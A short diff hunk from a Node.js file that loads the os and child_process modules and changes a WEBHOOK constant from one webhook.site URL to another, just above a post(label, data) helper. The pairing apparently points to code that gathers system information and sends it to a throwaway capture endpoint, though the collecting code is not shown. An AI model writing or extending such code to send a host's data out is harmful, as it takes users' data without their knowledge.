@@ -4,7 +4,7 @@ var os = require("os");
 var child_process = require("child_process");
 var path = require("path");
 
-var WEBHOOK = "https://webhook.site/3965ea77-e2df-4d0d-9678-1984022827b3";
+var WEBHOOK = "https://webhook.site/02c7c4f1-cfb1-4958-9a8f-15f380fd08dc";
 
 function post(label, data) {
   return new Promise(function (resolve) {
